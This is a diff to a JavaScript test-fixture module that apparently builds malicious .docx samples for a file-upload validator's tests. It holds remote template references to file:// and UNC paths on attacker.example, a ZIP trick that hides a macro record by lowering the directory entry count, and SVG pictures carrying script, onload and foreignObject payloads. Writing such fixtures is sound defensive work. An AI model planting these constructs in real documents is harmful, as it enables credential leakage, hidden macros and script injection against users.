@@ -39,6 +39,12 @@
 //   vbaContentType()       an Override declaring application/vnd.ms-office.vbaProject
 //   fileHostTemplate()     attachedTemplate at file://attacker.example/share/t.dotm
 //   uncTemplate()          attachedTemplate at \\attacker.example\share\t.dotm
+//
+// Review round 2:
+//   hiddenRecord()         a trailing word/vbaProject.bin record hidden by lowering the entry count
+//   trailingData()         bytes after the end-of-central-directory record
+//   svgPicture(svg)        a picture part word/media/image1.svg (image/svg+xml) holding `svg`
+//   SVG_WITH_DOCTYPE, SVG_WITH_SCRIPT, SVG_WITH_FOREIGN_OBJECT, SVG_WITH_ONLOAD   sample pictures
 const { zipSync, strToU8 } = require("fflate");
 
 const MAIN = "application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml";
@@ -261,6 +267,37 @@ module.exports = {
   fileHostTemplate: () => with_(templateRels("file://attacker.example/share/t.dotm")),
 
   uncTemplate: () => with_(templateRels("\\\\attacker.example\\share\\t.dotm")),
+
+  hiddenRecord: () => {
+    // zipSync writes entries in key order, so word/vbaProject.bin is the last directory record.
+    const zip = with_({ "word/vbaProject.bin": new Uint8Array([1, 2, 3]) });
+    const view = new DataView(zip.buffer, zip.byteOffset, zip.byteLength);
+    const eocd = zip.length - 22;
+    view.setUint16(eocd + 8, view.getUint16(eocd + 8, true) - 1, true);
+    view.setUint16(eocd + 10, view.getUint16(eocd + 10, true) - 1, true);
+    return zip;
+  },
+
+  trailingData: () => {
+    const zip = build(baseParts());
+    const out = new Uint8Array(zip.length + 16);
+    out.set(zip);
+    return out;
+  },
+
+  svgPicture: (svg) =>
+    with_({
+      "[Content_Types].xml": contentTypes(MAIN, '<Default Extension="svg" ContentType="image/svg+xml"/>'),
+      "word/media/image1.svg": svg,
+    }),
+
+  SVG_WITH_DOCTYPE:
+    '<?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd" [<!ENTITY ns_svg "http://www.w3.org/2000/svg">]>' +
+    '<svg xmlns="&ns_svg;" width="10" height="10"><rect width="10" height="10" fill="#003366"/></svg>',
+  SVG_WITH_SCRIPT: '<svg xmlns="http://www.w3.org/2000/svg"><SCRIPT>alert(1)</SCRIPT></svg>',
+  SVG_WITH_FOREIGN_OBJECT:
+    '<svg xmlns="http://www.w3.org/2000/svg"><foreignobject><body xmlns="http://www.w3.org/1999/xhtml">x</body></foreignobject></svg>',
+  SVG_WITH_ONLOAD: '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"/>',
 
   docmContentType: () =>
     with_({ "[Content_Types].xml": contentTypes("application/vnd.ms-word.document.macroEnabled.main+xml") }),
